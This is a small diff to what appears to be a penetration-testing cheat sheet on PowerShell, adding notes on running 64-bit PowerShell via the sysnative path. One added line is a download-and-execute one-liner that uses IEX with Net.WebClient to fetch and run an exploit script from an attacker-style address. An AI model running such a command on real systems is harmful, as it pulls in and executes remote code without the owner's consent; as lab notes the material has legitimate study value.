@@ -8,6 +8,11 @@
 ## Directory
 * Win2012: C:\Windows\SysNative\WindowsPowershell\v1.0\powershell.exe
 
+## Run using powershell 64 bit
+* `%SystemRoot%\sysnative\WindowsPowerShell\v1.0\powershell.exe`
+* `%SystemRoot%\sysnative\WindowsPowerShell\v1.0\powershell.exe "IEX(New-Object Net.WebClient).downloadString('http://10.10.14.10/39719.ps1')"`
+
+
 ## ExecutionPolicy
 ![image](https://user-images.githubusercontent.com/55306768/74001086-d0800c80-499c-11ea-9211-83c21155d7bb.png)
 
